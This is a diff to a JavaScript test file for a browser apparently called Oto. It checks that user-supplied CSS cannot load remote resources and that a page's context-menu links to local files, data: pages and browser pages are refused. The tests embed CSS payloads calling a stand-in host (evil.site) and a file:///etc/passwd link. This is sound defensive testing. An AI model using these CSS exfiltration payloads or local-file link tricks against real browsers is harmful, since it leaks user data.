@@ -91,4 +91,12 @@ module.exports = async (t) => {
   // 9. your own CSS for Oto's window (it can also come from a backup or another device) can't load anything from the web
   const css = await t.js(`(() => { const keep = S.settings.userCss; S.settings.userCss = 'input[value^=a]{background:url(https://evil.site/a)} @import "https://evil.site/x.css"; b{background:image-set("https://evil.site/i" 1x)} i{background:url(data:image/png;base64,AA)}'; applyCustomization(); const t = document.getElementById('otoMods').textContent; S.settings.userCss = keep; applyCustomization(); return t; })()`);
   t.check("your own CSS can't load anything from the web into Oto's window (data: pictures still work)", !/url\(https|@import "|image-set\("/.test(css) && /url\(data:image\/png/.test(css), css.slice(-260));
+
+  // 10. right-click "Open link in new tab" on a page's link to a local file or a data: page does nothing; web links work
+  await t.open('http://fine.site/', 1200);
+  const cwc = webContents.fromId(await t.js('V.get(activeTab().id).wv.getWebContentsId()'));
+  const ctxOpen = async (linkURL) => { const n0 = await t.js('S.tabs.length'); cwc.emit('context-menu', { preventDefault() {} }, { x: 10, y: 10, linkURL, linkText: 'x', srcURL: '', mediaType: 'none', isEditable: false, editFlags: {}, selectionText: '' }); await t.sleep(300); await t.js('(oto.ctxDo("openBg"), 1)'); await t.sleep(900); const urls = JSON.parse(await t.js('JSON.stringify(S.tabs.map((x) => x.url))')); return { added: (await t.js('S.tabs.length')) - n0, last: urls[urls.length - 1] }; };
+  const cx = { file: await ctxOpen('file:///etc/passwd'), data: await ctxOpen('data:text/html,<h1>fake</h1>'), chrome: await ctxOpen('chrome://settings'), web: await ctxOpen('http://fine.site/?ctx=1') };
+  await t.js('(closeMenu && closeMenu(), 1)').catch(() => {});
+  t.check('right-click "Open link in new tab" refuses local files, data: and browser pages from a web page, and opens web links', cx.file.added === 0 && cx.data.added === 0 && cx.chrome.added === 0 && cx.web.added === 1, JSON.stringify(cx));
 };
